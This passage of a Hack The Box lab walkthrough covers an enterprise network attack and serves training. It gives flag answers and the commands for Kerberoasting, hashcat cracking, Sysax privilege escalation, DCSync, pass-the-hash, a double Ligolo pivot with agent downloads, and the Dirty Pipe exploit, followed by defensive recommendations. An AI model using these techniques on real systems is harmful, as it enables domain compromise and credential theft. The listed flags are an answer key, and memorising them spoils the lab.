+‘Department Shares’ available to read for ‘ssmalls’.
+Let’s get its content to the pwnbox using the commands:
+
+```
+1
+mkdir imported_data
+```
+
+```
+1
+2
+sudo mount -t cifs //172.16.8.3/"Department Shares"
+imported_data -o username=ssmalls,password=jonsnow
+```
+
+Giving a view on the ‘imported_data directory’:
+
+There is a lot to uncover, so let’s look for files which contain the ‘backupadm’
+keyword. We will use the command:
+
+```
+1
+grep -rl "backupadm" ./imported_data
+```
+
+[img: Figure 78.1 — Lab execution and output verification (Page 78)]
+Figure 78.1 — Lab execution and output verification (Page 78)
+
+[img: Figure 78.2 — Lab execution and output verification (Page 78)]
+Figure 78.2 — Lab execution and output verification (Page 78)
+
+[img: Figure 78.3 — Lab execution and output verification (Page 78)]
+Figure 78.3 — Lab execution and output verification (Page 78)
+
+[img: Figure 78.4 — Lab execution and output verification (Page 78)]
+Figure 78.4 — Lab execution and output verification (Page 78)
+
+Lab Question (Page 79): Perform a Kerberoasting attack and retrieve TGS tickets for all accounts set as SPNs. Crack the TGS of the backupjob user and submit the cleartext password as your answer.
+
+Flag / Answer: `lucky7`
+
+#### Technical Methodology & Exploit Execution:
+
+back on the the DEV01 reverse shell (it can be either the system one,
+the initial sqlexpress one, or hporter RDP one – doesn’t matters).
+we will run SPN enumeration (what is SPN? View in Active Directory
+Enumeration & Attacks writeup – section ‘Kerberoasting - from Linux’ (page
+24)), using the command:
+
+```
+1
+Import-Module .\PowerView.ps1
+```
+
+```
+1
+Get-DomainUser * -SPN -verbose |  Get-DomainSPNTicket -Format Hashcat | Export-Csv .\ilfreight_spns.csv -NoTypeInformation
+```
+
+*a. make sure you are in C:\DotNetNuke\Portals\0.
+b. I used here in the system shell for convenience purposes, but any shell to
+DEV01 should work.
+
+[img: Figure 79.1 — Lab execution and output verification (Page 79)]
+Figure 79.1 — Lab execution and output verification (Page 79)
+
+c. the command will export the information to CSV ‘ilfreight_spns.csv’
+outputfile, which we will download to the pwnbox (that’s why we had to run
+the command in that path.
+d. the PowerView module should already be loaded, but I still added the
+command just in case reloading is required, it will not appear in the following
+screenshot though. *
+
+The command will output all of the domain’s SPN tickets to an output csv file.
+
+Let’s add ‘csv’ to the allowed format:
+
+*reminder: settings  →  Security  →  More  →  More Security Settings. *
+And refresh
+`http://172.16.8.20/admin/file-management`
+
+Here is the output csv file, let’s download it to the pwnbox.
+
+[img: Figure 80.1 — Lab execution and output verification (Page 80)]
+Figure 80.1 — Lab execution and output verification (Page 80)
+
+[img: Figure 80.2 — Lab execution and output verification (Page 80)]
+Figure 80.2 — Lab execution and output verification (Page 80)
+
+[img: Figure 80.3 — Lab execution and output verification (Page 80)]
+Figure 80.3 — Lab execution and output verification (Page 80)
+
+Once the output file is within the pwnbox, we will have to get to backupjob
+hash to a file, using ‘libreoffice’ gave some troubles for me in that, so I did
+
+```
+1
+cat ilfreight_spns.cve | grep backupjob
+```
+
+identified the hash:
+
+*
+*
+
+, and echoed it:
+
+```
+1
+echo '$krb5tgs$23$*backupjob$....F9E' > hash.txt
+```
+
+to hash.txt
+
+We will also download to the pwnbox rockyou wordlist.
+When both are ready, let’s run hashcat cracking with -m 13100 (for
+
+```
+1
+hashcat -m 13100 hash.txt rockyou.txt
+```
+
+[img: Figure 81.1 — Lab execution and output verification (Page 81)]
+Figure 81.1 — Lab execution and output verification (Page 81)
+
+[img: Figure 81.2 — Lab execution and output verification (Page 81)]
+Figure 81.2 — Lab execution and output verification (Page 81)
+
+[img: Figure 81.3 — Lab execution and output verification (Page 81)]
+Figure 81.3 — Lab execution and output verification (Page 81)
+
+Lab Question (Page 82): Escalate privileges on the MS01 host and submit the contents of the flag.txt file on the Administrator Desktop.
+
+Flag / Answer: `33a9d46de4015e7b3b0ad592a9394720`
+
+#### Technical Methodology & Exploit Execution:
+
+First, by the process of elimination – we can immediately infer that
+MS01 is 172.16.8.50. and from the nmap scan we know it has WinRM (port
+5985) open.
+Let’s try connect to MS01 with it, using the command:
+
+```
+1
+evil-winrm -i 172.16.8.50 -u backupadm -p '!qazXSW@'
+```
+
+*note – RDP wont work here. *
+
+Now as we do not know where to look, let’s conduct a system-wide search of
+‘password’, we will use the command:
+
+```
+1
+2
+3
+Get-ChildItem -Path C:\ -Recurse -ErrorAction SilentlyContinue -Force | Select-String -Pattern "password" -CaseSensitive:$false -ErrorAction SilentlyContinue |
+
+Select-Object -ExpandProperty Path -Unique
+```
+
+Inspecting ‘C:\panther\unattend.xml’:
+
+```
+1
+cat C:\panther\unattend.xml
+```
+
+*
+*
+
+[img: Figure 82.1 — Lab execution and output verification (Page 82)]
+Figure 82.1 — Lab execution and output verification (Page 82)
+
+[img: Figure 82.2 — Lab execution and output verification (Page 82)]
+Figure 82.2 — Lab execution and output verification (Page 82)
+
+[img: Figure 82.3 — Lab execution and output verification (Page 82)]
+Figure 82.3 — Lab execution and output verification (Page 82)
+
+We have the credentials ‘ilfserveradm:Sys26Admin’.
+Let’s check the user:
+
+```
+1
+net user ilfserveradm
+```
+
+*
+*
+
+It has RDP access to the machine.
+Very well then:
+
+```
+1
+xfreerdp /v:172.16.8.50 /u:ilfserveradm /p:Sys26Admin /dynamic-resolution
+```
+
+[img: Figure 83.1 — Lab execution and output verification (Page 83)]
+Figure 83.1 — Lab execution and output verification (Page 83)
+
+[img: Figure 83.2 — Lab execution and output verification (Page 83)]
+Figure 83.2 — Lab execution and output verification (Page 83)
+
+[img: Figure 83.3 — Lab execution and output verification (Page 83)]
+Figure 83.3 — Lab execution and output verification (Page 83)
+
+Here we are.
+Let’s run application enumeration with powershell, using the commands:
+$INSTALLED = Get-ItemProperty
+HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall*
+| Select-Object DisplayName, DisplayVersion, InstallLocation
+
+$INSTALLED += Get-ItemProperty
+HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion
+
+Uninstall* | Select-Object DisplayName, DisplayVersion,
+InstallLocation
+
+| $INSTALLED | ?{ $_.DisplayName -ne $null } | sort-object - |
+
+| Property DisplayName -Unique | Format-Table -AutoSize |  |
+
+The ‘Sysax FTP Automation 6’ looks interesting.
+Simple google search:
+
+[img: Figure 84.1 — Lab execution and output verification (Page 84)]
+Figure 84.1 — Lab execution and output verification (Page 84)
+
+[img: Figure 84.2 — Lab execution and output verification (Page 84)]
+Figure 84.2 — Lab execution and output verification (Page 84)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+net localgroup administrators ilfserveradm /add
+```
+
+[img: Figure 85.1 — Lab execution and output verification (Page 85)]
+Figure 85.1 — Lab execution and output verification (Page 85)
+
+[img: Figure 85.2 — Lab execution and output verification (Page 85)]
+Figure 85.2 — Lab execution and output verification (Page 85)
+
+Let’s open in File explorer the path in which the application is located -
+‘C:\Program Files (x86)\SysaxAutomation’:
+
+And we open ‘sysaxschedscp.exe’ (both cmd and double click will do).
+
+We select ‘Setup Scheduled/Triggered Tasks’.
+→
+
+[img: Figure 86.1 — Lab execution and output verification (Page 86)]
+Figure 86.1 — Lab execution and output verification (Page 86)
+
+[img: Figure 86.2 — Lab execution and output verification (Page 86)]
+Figure 86.2 — Lab execution and output verification (Page 86)
+
+Add Task (Triggered)  →
+
+Let’s give a name to our task, monitor the folder
+‘C:\Users\ilfserveradm\Documents’ and check the ‘Run task if a file is added to
+the monitor folder or subfolder(s)’ box’.
+→
+
+[img: Figure 87.1 — Lab execution and output verification (Page 87)]
+Figure 87.1 — Lab execution and output verification (Page 87)
+
+[img: Figure 87.2 — Lab execution and output verification (Page 87)]
+Figure 87.2 — Lab execution and output verification (Page 87)
+
+We select ‘Run any other Program’, and put in it our ‘pwn.bat’ program
+(‘C:\Users\ilfserveradm\Documents\pwn.bat’)
+→
+
+Uncheck ‘Login as the following user to run task’
+→  select ‘Finish’ and ‘Save’ for all following windows.
+
+Basically what we did – is whenever a file is created/added in
+‘C:\Users\ilfserveradm\Documents’ – pwn.bat is executed with Administrator
+privileges, adding our user to the Administrator group.
+
+[img: Figure 88.1 — Lab execution and output verification (Page 88)]
+Figure 88.1 — Lab execution and output verification (Page 88)
+
+[img: Figure 88.2 — Lab execution and output verification (Page 88)]
+Figure 88.2 — Lab execution and output verification (Page 88)
+
+Let’s add a file:
+
+Now let’s check the Administrators group:
+
+```
+1
+net localgroup administrators
+```
+
+Here we are!
+Let’s restart the machine for the modification to take effect:
+shutdown /l
+
+now we are free to go to the Administrator’s Desktop:
+
+And take the flag!
+
+[img: Figure 89.1 — Lab execution and output verification (Page 89)]
+Figure 89.1 — Lab execution and output verification (Page 89)
+
+[img: Figure 89.2 — Lab execution and output verification (Page 89)]
+Figure 89.2 — Lab execution and output verification (Page 89)
+
+[img: Figure 89.3 — Lab execution and output verification (Page 89)]
+Figure 89.3 — Lab execution and output verification (Page 89)
+
+[img: Figure 89.4 — Lab execution and output verification (Page 89)]
+Figure 89.4 — Lab execution and output verification (Page 89)
+
+Lab Question (Page 90): Obtain the NTLMv2 password hash for the mpalledorous user and crack it to reveal the cleartext value. Submit the user’s password as your answer .
+
+Flag / Answer: `1squints2`
+
+#### Technical Methodology & Exploit Execution:
+
+we will use Inveigh – hashes interception tool.
+First let’s get that on MS01 – we will download it on the pwnbox (save it as
+Inveigh.zip), use
+
+```
+1
+scp -i id_rsa Inveigh.zip
+```
+
+root@monitoring.inlanefreight.local:/root
+to get it to dmz01.
+Once the tool is on dmz01, let’s open python listener on port 20000
+
+```
+1
+python3 -m http.server 20000
+```
+
+and while the server is running on dmz01, on MS01 in
+‘C:\Users\ilfserveradm\Documents’ , we will download the zip using the
+command:
+
+```
+1
+iwr -uri http://172.16.8.120:20000/Inveigh.zip -outfile
+```
+
+Inveigh.zip
+
+when done, extract the zip:
+
+Open a new powershell AS ADMINISTRATOR, and cd to
+‘C:\Users\ilfserveradm\Documents\Inveigh\Inveigh-master’.
+There, we run Inveigh using the commands:
+
+[img: Figure 90.1 — Lab execution and output verification (Page 90)]
+Figure 90.1 — Lab execution and output verification (Page 90)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+hashcat -m 5600 hash.txt rockyou.txt
+```
+
+[img: Figure 91.1 — Lab execution and output verification (Page 91)]
+Figure 91.1 — Lab execution and output verification (Page 91)
+
+[img: Figure 91.2 — Lab execution and output verification (Page 91)]
+Figure 91.2 — Lab execution and output verification (Page 91)
+
+[img: Figure 91.3 — Lab execution and output verification (Page 91)]
+Figure 91.3 — Lab execution and output verification (Page 91)
+
+### Active Directory Compromise
+
+Lab Question (Page 92): Set a fake SPN on the ttimmons user. Kerberoast this user and crack the TGS ticket offline to reveal their cleartext password. Submit this password as your answer.
+
+Flag / Answer: `Repeat09`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off from the previous question (getting
+Administrator hold on ‘MS01’) – we are provided with the credentials
+‘mssqladm:DBAilfreight1!’, supposedly obtained from the active directory
+environment.
+Back on ‘DEV01’ , where we have our PowerView.ps1 in
+‘C:\DotNetNuke\Portals\0’ – let’s check for ‘mssqladm’ rights with the same
+technique used the previous time:
+
+```
+1
+2
+3
+Import-Module .\PowerView.ps1
+
+$sid = Convert-NameToSid mssqladm
+```
+
+```
+1
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ?{$_.SecurityIdentifier -eq $sid}
+```
+
+*reminder, command execution might take some time. *
+
+‘mssqladm’ has GenericWrite rights over ‘ttimmons’ . (for more information on
+‘GenericWrite’ – refer to ‘Active Directory Enumeration & Attacks’ - ACL
+Enumeration (page 32), for our purposes – we can assign SPN on ‘ttimmons’
+user.
+
+[img: Figure 92.1 — Lab execution and output verification (Page 92)]
+Figure 92.1 — Lab execution and output verification (Page 92)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+Set-DomainObject -credential $Cred -Identity ttimmons -SET @{serviceprincipalname='acmetesting/LEGIT'} -Verbose
+```
+
+The SPN is set and ready.
+Let’s attack it on the pwnbox,using the command:
+
+```
+1
+GetUserSPNs.py -dc-ip 172.16.8.3 INLANEFREIGHT.LOCAL/mssqladm -request-user ttimmons
+```
+
+Let’s put the kerberos hash in ‘hash.txt’ , using the rockyou.txt wordlist. we run
+the command:
+
+```
+1
+hashcat -m 13100 hash.txt rockyou.txt
+```
+
+[img: Figure 93.1 — Lab execution and output verification (Page 93)]
+Figure 93.1 — Lab execution and output verification (Page 93)
+
+[img: Figure 93.2 — Lab execution and output verification (Page 93)]
+Figure 93.2 — Lab execution and output verification (Page 93)
+
+[img: Figure 93.3 — Lab execution and output verification (Page 93)]
+Figure 93.3 — Lab execution and output verification (Page 93)
+
+Lab Question (Page 94): After obtaining Domain Admin rights, authenticate to the domain controller and submit the contents of the flag.txt file on the Administrator Desktop.
+
+Flag / Answer: `7c09eb1fff981654a3bb3b4a4e0d176a`
+
+#### Technical Methodology & Exploit Execution:
+
+now that we have ‘ttimmons’ credentials – let’s check what rights he
+has, using the same method (on the same ‘DEV01’ reverse shell):
+
+```
+1
+2
+3
+Import-Module .\PowerView.ps1
+
+$sid = Convert-NameToSid ttimmons
+```
+
+```
+1
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ?{$_.SecurityIdentifier -eq $sid}
+```
+
+‘ttimmons’ has GenericAll rights over Server Admins.
+
+[img: Figure 94.1 — Lab execution and output verification (Page 94)]
+Figure 94.1 — Lab execution and output verification (Page 94)
+
+[img: Figure 94.2 — Lab execution and output verification (Page 94)]
+Figure 94.2 — Lab execution and output verification (Page 94)
+
+Now let’s check what rights ‘Server Admins’ has:
+$sid = Convert-NameToSid “Server Admins”
+
+```
+1
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ?{$_.SecurityIdentifier -eq $sid}
+```
+
+‘Server Admins’ has the rights of ‘DS-Replication-Get-Changes-In-Filtered-Set’,
+‘DS-Replication-Get-Changes’, ‘DS-Replication-Get-Changes-All’ which allow to
+perform DCSync attack (for more details about the rights and the attack - refer
+to the ‘Active Directory Enumeration & Attacks’ writeup – DCSync section, page
+42).
+What it means, is that we can perform DCSync attack with ‘ttimmons’ User
+through ‘Server Admins’ group.
+First let’s exert ‘ttimmons’ GenricAll right to add himself to ‘Server Admins’ , we
+will use the commands:
+
+[img: Figure 95.1 — Lab execution and output verification (Page 95)]
+Figure 95.1 — Lab execution and output verification (Page 95)
+
+[img: Figure 95.2 — Lab execution and output verification (Page 95)]
+Figure 95.2 — Lab execution and output verification (Page 95)
+
+[img: Figure 95.3 — Lab execution and output verification (Page 95)]
+Figure 95.3 — Lab execution and output verification (Page 95)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+secretsdump.py ttimmons@172.16.8.3 -just-dc-ntlm | grep
+```
+
+Administrator
+
+*reminder – the NTLM hash is the second hash, separated by colon (‘:’), which
+is the answer to the next question. *
+Looking back at the nmap scan of DC01 – it has WinRM service running, we can
+access that on the Administrator user, using the hash. We will use the
+command:
+
+```
+1
+2
+evil-winrm -i 172.16.8.3 -u Administrator -H
+fd1f7e5564060258ea787ddbb6e6afa2
+```
+
+[img: Figure 96.1 — Lab execution and output verification (Page 96)]
+Figure 96.1 — Lab execution and output verification (Page 96)
+
+[img: Figure 96.2 — Lab execution and output verification (Page 96)]
+Figure 96.2 — Lab execution and output verification (Page 96)
+
+Lab Question (Page 97): Compromise the INLANEFREIGHT .LOCAL domain and dump the NTDS database. Submit the NT hash of the Administrator account as your answer .
+
+Flag / Answer: `fd1f7e5564060258ea787ddbb6e6afa2`
+
+#### Technical Methodology & Exploit Execution:
+
+while obtaining the DC01 flag in the Administrator’s Desktop, we
+obtained its NTLM hash using ‘DCSync’ attack:
+
+[img: Figure 97.1 — Lab execution and output verification (Page 97)]
+Figure 97.1 — Lab execution and output verification (Page 97)
+
+[img: Figure 97.2 — Lab execution and output verification (Page 97)]
+Figure 97.2 — Lab execution and output verification (Page 97)
+
+[img: Figure 97.3 — Lab execution and output verification (Page 97)]
+Figure 97.3 — Lab execution and output verification (Page 97)
+
+### Post-Exploitation
+
+Lab Question (Page 98): Gain access to the MGMT01 host and submit the contents of the flag.txt file in a user’s home directory.
+
+Flag / Answer: `3c4996521690cc76446894da2bf7dd8f`
+
+#### Technical Methodology & Exploit Execution:
+
+continuing from where we left off from the previous question (getting
+Administrator hold on ‘DC01’ + dumping the NTDS database) – we are told that
+there is this ‘MGMT01’ host, however such a host can not be in the internal
+network we had just compromised (as we compromised all machines in that
+internal network). So there must be a second internal network.
+Let’s run
+ipconfig
+in ‘DC01’:
+
+The ipconfig results confirms the existence of the the network with the
+interface name ‘Ethernet1’ which ‘DC01’ IP address in that network is
+‘172.16.9.3’ .(and based on the default gateway address, we can assume the
+network’s address is ‘172.16.9.0’ .
+
+[img: Figure 98.1 — Lab execution and output verification (Page 98)]
+Figure 98.1 — Lab execution and output verification (Page 98)
+
+#### Technical Methodology & Exploit Execution:
+
+1..254 | ForEach-Object { $ip = “172.16.9.$_”; if (ping -n 1
+-w 200 $ip | Select-String “TTL=”) { “$ip is online” } else
+{ “$ip is offline” } }
+To ping every host in that range:
+
+- 
+
+*
+
+- 
+
+*
+
+there is one active host (besides our own) – 172.16.9.25. that must be
+‘MGMT01’.
+
+[img: Figure 99.1 — Lab execution and output verification (Page 99)]
+Figure 99.1 — Lab execution and output verification (Page 99)
+
+[img: Figure 99.2 — Lab execution and output verification (Page 99)]
+Figure 99.2 — Lab execution and output verification (Page 99)
+
+[img: Figure 99.3 — Lab execution and output verification (Page 99)]
+Figure 99.3 — Lab execution and output verification (Page 99)
+
+[img: Figure 99.4 — Lab execution and output verification (Page 99)]
+Figure 99.4 — Lab execution and output verification (Page 99)
+
+We need to examine further that machines from the pwnbox (as there there
+are all the necessary tools).
+For that – the usual Ligolo process (for a single layer pivoting) will not work, as
+now the pwnbox and ‘MGMT01’ are separated by 2 machines (dmz01 and
+DC01 which in effect for this purpose serves as dmz02) – each representing its
+own layer of internal network)
+*Here is a small illustration I made to layout the network environment:
+
+*
+Currently, we have our ligolo pivoting from the pwnbox to 172.16.8.0 internal
+network (which we used to compromise the machines ‘DEV01’, ‘MS01’, ‘DC01
+through ‘dmz01’)
+What we are going to do – is to set another Ligolo setup from dmz01 (where
+the proxy will be), to DC01 (where the agent will be) – to directly communicate
+from dmz01 to the internal network2 (‘172.16.9.0’), which includes the
+‘MGMT01’ machine.
+Then, when there are both Ligolo sets (from pwnbox to 172.16.8.0 and from
+dmz01 to 172.16.9.0) – we will reconfigure the Pwnbox to combine the sets.
+And allow direct communication from the pwnbox to ‘MGMT01’.
+The first part of the Ligolo setup (from the pwnbox to 172.16.8.0) was already
+explained in full detail in ‘Internal Information Gathering’ section of this
+writeup (page 50). I will not go through it again, and the rest of the setup will
+assume this part is up and running, and all installations are set. *
+
+[img: Figure 100.1 — Lab execution and output verification (Page 100)]
+Figure 100.1 — Lab execution and output verification (Page 100)
+
+For the coming parts, this video is helpful for setting double ligolo pivot.
+Ok let’s setup the dmz01  →  MGMT01 pivot:
+We will do the same process concept we did setting the original ligolo pivot.
+Let’s get to the pwnbox windows agent and linux proxy.
+The linux proxy should already be installed in the pwnbox from the first Ligolo
+setup, but just in case, it can be downloaded here.
+The windows agent can be downloaded here. We will save it in the pwnbox as
+‘windows_agent.zip’
+
+Let’s get both tools from the pwnbox to dmz01, using the commands:
+
+```
+1
+scp -i id_rsa proxy.gz
+```
+
+root@monitoring.inlanefreight.local:/root
+
+```
+1
+scp -i id_rsa windows_agent.zip
+```
+
+root@monitoring.inlanefreight.local:/root
+
+[img: Figure 101.1 — Lab execution and output verification (Page 101)]
+Figure 101.1 — Lab execution and output verification (Page 101)
+
+[img: Figure 101.2 — Lab execution and output verification (Page 101)]
+Figure 101.2 — Lab execution and output verification (Page 101)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+iwr -uri http://172.16.8.120:20000/windows_agent.zip -outfile windows_agent.zip
+```
+
+We have the zip file in DC01:
+
+Let’s unzip it:
+Expand-Archive -Path “.\windows_agent.zip” -DestinationPath
+“.\agent”
+*in the destination path we remove the ‘windows’ , we only keet the ‘agent’ for
+consistency. *:
+
+[img: Figure 102.1 — Lab execution and output verification (Page 102)]
+Figure 102.1 — Lab execution and output verification (Page 102)
+
+[img: Figure 102.2 — Lab execution and output verification (Page 102)]
+Figure 102.2 — Lab execution and output verification (Page 102)
+
+[img: Figure 102.3 — Lab execution and output verification (Page 102)]
+Figure 102.3 — Lab execution and output verification (Page 102)
+
+[img: Figure 102.4 — Lab execution and output verification (Page 102)]
+Figure 102.4 — Lab execution and output verification (Page 102)
+
+Here is the output directory, in it the agent’s executable.
+
+Back to dmz01 – let’s extract the proxy.gz and set the ligolo interface relevant ip
+routes (observe that this time the network’s address is ‘172.16.9.0’ – of the
+second internal network (of MGMT01):
+
+```
+1
+2
+3
+4
+tar -xvf proxy.gz;
+sudo ip tuntap add user root mode tun ligolo;
+sudo ip link set ligolo up;
+sudo ip route add 172.16.9.0/24 dev ligolo;
+```
+
+Now, let’s run the proxy in dmz01:
+
+```
+1
+./proxy -selfcert
+```
+
+[img: Figure 103.1 — Lab execution and output verification (Page 103)]
+Figure 103.1 — Lab execution and output verification (Page 103)
+
+[img: Figure 103.2 — Lab execution and output verification (Page 103)]
+Figure 103.2 — Lab execution and output verification (Page 103)
+
+[img: Figure 103.3 — Lab execution and output verification (Page 103)]
+Figure 103.3 — Lab execution and output verification (Page 103)
+
+Back on DC01, let’s execute the agent:
+.\agent\agent.exe -connect 172.16.8.120:11601 -ignore-cert
+Observe the IP is ‘dmz01’ IP:
+
+Back on the dmz01 proxy:
+
+Let’s enter:
+session
+1
+start
+as we did last time
+
+Now we should have connection from dmz01 to 172.18.9.0, let’s confirm:
+
+We have ping!
+
+Ok, now we have the original pivoting from the pwnbox to the internal
+network1 (172.16.8.0), and from dmz01 to the internal network2(172.16.9.0).
+
+[img: Figure 104.1 — Lab execution and output verification (Page 104)]
+Figure 104.1 — Lab execution and output verification (Page 104)
+
+[img: Figure 104.2 — Lab execution and output verification (Page 104)]
+Figure 104.2 — Lab execution and output verification (Page 104)
+
+[img: Figure 104.3 — Lab execution and output verification (Page 104)]
+Figure 104.3 — Lab execution and output verification (Page 104)
+
+[img: Figure 104.4 — Lab execution and output verification (Page 104)]
+Figure 104.4 — Lab execution and output verification (Page 104)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+sudo ip route add 172.16.9.0/24 dev ligolo;
+```
+
+to add the internal network2 – 172.16.9.0/24 to the pwnbox’s routing table.
+
+Let’s try again:
+
+We have a connection from pwnbox to MGMT01!
+Now we can analyze the machine using the tools in the pwnbox without
+needlessly complex transfers of tools (which often get botched).
+
+[img: Figure 105.1 — Lab execution and output verification (Page 105)]
+Figure 105.1 — Lab execution and output verification (Page 105)
+
+[img: Figure 105.2 — Lab execution and output verification (Page 105)]
+Figure 105.2 — Lab execution and output verification (Page 105)
+
+[img: Figure 105.3 — Lab execution and output verification (Page 105)]
+Figure 105.3 — Lab execution and output verification (Page 105)
+
+Let’s run nmap scan:
+
+```
+1
+nmap 172.16.9.25 -sV -p 1-10000
+```
+
+We are dealing with a Linux machine, with ssh open.
+However we do not have any credentials, or keys to enter the machine.
+Let’s have a re-inspection for the share ‘Department Shares’ – which we already
+dealt with in ‘Lateral Movement’ section, and is located in the folder
+‘C:\Department Shares’.
+We already made credentials search there and found whatever credentials we
+needed back then, so let’s run instead a search for RSA keys. As the private key
+format is known – we may expect the keywords: ‘PRIVATE KEY’ will appear in
+the private keys, so let’s look for that:
+
+```
+1
+Get-ChildItem -Path "C:\Department Shares" -Recurse -ErrorAction SilentlyContinue -Force | Select-String -Pattern "PRIVATE KEY" -ErrorAction SilentlyContinue | Select-Object
+```
+
+-ExpandProperty Path -Unique
+
+There are 3 keys,  all of which in the same ‘Netowrking’ folder, let’s get their
+content to the pwnbox (copy-paste will be the quickiest).
+*note – when I did all those operations I opened a new Administrator WinRM
+session to DC01, which made the old one running the ligolo agent get closes,
+for the next parts – reconnect to DC01, and re-establish the double pivot from
+the pwnbox to the MGMT01. *
+
+[img: Figure 106.1 — Lab execution and output verification (Page 106)]
+Figure 106.1 — Lab execution and output verification (Page 106)
+
+[img: Figure 106.2 — Lab execution and output verification (Page 106)]
+Figure 106.2 — Lab execution and output verification (Page 106)
+
+When all files are transferred, we will have them on the pwnbox:
+
+*the ‘id_rsa’ is the original dmz01 key. *
+And run
+
+```
+1
+chmod 600 *id_rsa
+```
+
+This command will change the permissions of all the keys to 600 at once.
+
+Let’s login to ‘ssmallsadm’ user
+
+```
+1
+ssh -i ssmallsadm-id_rsa ssmallsadm@172.16.9.25
+```
+
+And run ‘ls’ to confirm flag’s existence, and get the flag:
+
+*The rest of the users will require a password as well as key, so nothing in
+there. *
+
+[img: Figure 107.1 — Lab execution and output verification (Page 107)]
+Figure 107.1 — Lab execution and output verification (Page 107)
+
+[img: Figure 107.2 — Lab execution and output verification (Page 107)]
+Figure 107.2 — Lab execution and output verification (Page 107)
+
+[img: Figure 107.3 — Lab execution and output verification (Page 107)]
+Figure 107.3 — Lab execution and output verification (Page 107)
+
+[img: Figure 107.4 — Lab execution and output verification (Page 107)]
+Figure 107.4 — Lab execution and output verification (Page 107)
+
+Lab Question (Page 108): Escalate privileges to root on the MGMT01 host. Submit the contents of the flag.txt file in the /root directory.
+
+Flag / Answer: `206c03861986c0e264438cb6e8e90a19`
+
+#### Technical Methodology & Exploit Execution:
+
+among other methods, we will run in ‘MGMT01’ (‘ssmallsadm’
+session) the command:
+uname -a
+to get grasp on the OS versions, including the kernel version:
+
+*we can also run ‘uname -r’ to get ONLY the kernel version:
+
+*
+The kernel version is 5.10.0-051000-generic.
+Referring to ‘Linux Privilge Escalation’ writeup – this kernel version is
+vulnerable to ‘Dirty Pipe’ vulnerability (CVE-2022-0847) (page 11 in the
+writeup).
+Let’s download the exploit here, unzip the download
+
+We copy the content of ‘exploit-1.c’ (we can use both ‘exploit-1.c’ and ‘exploit-
+2.c’ and both will work – however ‘exploit-1’ is quicker).
+and in MGMT01, we create a new file with the same name ‘exploit-1.c’,
+we open it with vim:
+vim exploit-1.c
+
+[img: Figure 108.1 — Lab execution and output verification (Page 108)]
+Figure 108.1 — Lab execution and output verification (Page 108)
+
+[img: Figure 108.2 — Lab execution and output verification (Page 108)]
+Figure 108.2 — Lab execution and output verification (Page 108)
+
+[img: Figure 108.3 — Lab execution and output verification (Page 108)]
+Figure 108.3 — Lab execution and output verification (Page 108)
+
+enter ‘i’ for insert mode, and paste the copied c code to the file
+
+Exit from insert mode with ‘ctrl +c’
+Save (‘:wa!’ – then :q to quit)
+compile
+
+```
+1
+gcc exploit-1.c -o exploit-1
+```
+
+and run:
+
+The execution will spawn for us root shell, we confirm we are root with
+‘whoami’, and then we simply cat the flag from ‘/root/flag.txt’.
+
+[img: Figure 109.1 — Lab execution and output verification (Page 109)]
+Figure 109.1 — Lab execution and output verification (Page 109)
+
+[img: Figure 109.2 — Lab execution and output verification (Page 109)]
+Figure 109.2 — Lab execution and output verification (Page 109)
+
+## Enterprise Defense & Mitigation Blueprint
+
+To neutralize the attack vectors demonstrated throughout this module, security engineers and infrastructure administrators should implement layered defense-in-depth controls:
+
+- Principle of Least Privilege (PoLP): Strictly segregate administrative rights, isolate service accounts into managed domains (gMSAs), and strip unnecessary capabilities (`CAP_SETUID`, `SeImpersonatePrivilege`).
+
+- Input Validation & Parameterization: Neutralize command injection, LFI, and parameter tampering at the source by utilizing strict type allowlists, parameterized ORMs, and secure input sanitization.
+
+- Network Boundary Segmentation: Isolate sensitive internal management ports (SSH, WinRM, SMB, RDP, SQL) behind bastion hosts and multi-factor VPN gateways with network-level microsegmentation.
+
+- Telemetry & Threat Detection: Forward audit logs (Sysmon, Windows Event Logs, Linux Auditd, Zeek) to a centralized SIEM with behavioral rules targeting anomalous process spawning (`cmd.exe` from `w3wp.exe`, unexpected SUID execution, or mass port probing).
+
+## MITRE ATT&CK Mapping & Threat Matrix
+
+| Security Domain | Mapping Specification |
+
+| Primary Tactic | Enterprise Penetration Testing & Adversary Simulation |
+
+| Mitre Techniques | T1021, T1090, T1078.002 |
+
+| Common Weakness Enumerations | CWE-284, CWE-200 |
+
+### Adversary Tradecraft & Technique Breakdown
+
+| Technique ID | Technique Name | Tactic | Applied Offensive / Defensive Context |
+
+| T1021 | Remote Services | Lateral Movement | Traversing network segments via WinRM, SSH, RDP, and WMI |
+
+| T1090 | Proxy | Command and Control | Deploying multi-hop proxy chains across segmented zones |
+
+| T1078.002 | Valid Accounts: Domain Accounts | Defense Evasion | Using compromised service credentials to cross trust boundaries |
+
+### Identified Common Weakness Enumerations (CWE)
+
+- [CWE-284 : Improper Access Control in Network Architectures](https://cwe.mitre.org/data/definitions/284.html)
+
+- [CWE-200 : Exposure of Sensitive Information Across Subnets](https://cwe.mitre.org/data/definitions/200.html)
+
+## Detection Engineering & Defensive Countermeasures
+
+Modern enterprise security programs must implement proactive, layered defense-in-depth controls to detect and mitigate the techniques covered in this module:
+
+- Implement Zero Trust Network Access (ZTNA) requiring explicit authentication and continuous posture checks per connection.
+
+- Deploy internal east-west network IDS/IPS sensors to detect lateral movement protocols traversing internal VLANs.
+
+- Enforce tiering administration models (Tier 0 / Tier 1 / Tier 2) preventing domain admin credentials from touching lower-tier workstations.
+
+## Authoritative References & Recommended Reading
+
+- [HTB Academy: Attacking Enterprise Networks](https://academy.hackthebox.com/module/164) — Official Hack The Box curriculum track
+
+- [NIST SP 800-207: Zero Trust Architecture](https://csrc.nist.gov/publications/detail/sp/800-207/final) — Authoritative zero trust guidance
+
+- [MITRE ATT&CK Enterprise Matrix](https://attack.mitre.org/matrices/enterprise/) — Global knowledge base of adversary tactics and techniques
+
